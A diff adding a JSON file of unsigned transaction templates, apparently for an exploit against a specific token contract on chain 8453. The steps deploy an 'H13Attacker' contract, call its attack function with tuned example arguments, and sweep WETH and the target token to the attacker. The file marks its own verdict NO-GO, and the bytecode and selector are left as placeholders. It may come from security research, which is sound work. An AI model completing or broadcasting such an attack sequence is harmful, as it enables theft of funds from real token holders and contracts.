@@ -1,0 +1,11 @@
+{
+  "chain_id": 8453,
+  "note": "Unsigned transaction templates for EX-359. H13Attacker deployment bytecode is produced by solc/forge; calldata below is ABI calldata for the attack call. No keys included. Verdict NO-GO; do not broadcast without reviewing REPORT.md.",
+  "from": "0x000000000000000000000000000000000000bEEF",
+  "transactions": [
+    {"step": 1, "kind": "contract_creation", "contract": "H13Attacker", "constructor_args": "address token (e.g. 0x51FF8D8c50C097f00eD4B7f2dB041B499E45DB07)", "value_wei": "0"},
+    {"step": 2, "kind": "call", "to": "ATTACKER_CONTRACT", "function": "attack(uint256,uint256,bool)", "signature": "0x...", "args_example": ["24551312670012", "0", "true"], "note": "preload WETH/token <= pending fee; 99% leaves dust for recipient distribution and avoids swap dust revert"},
+    {"step": 3, "kind": "call", "to": "ATTACKER_CONTRACT", "function": "sweep(address)", "args_example": ["0x4200000000000000000000000000000000000006"]},
+    {"step": 4, "kind": "call", "to": "ATTACKER_CONTRACT", "function": "sweep(address)", "args_example": ["TARGET_TOKEN"]}
+  ]
+}
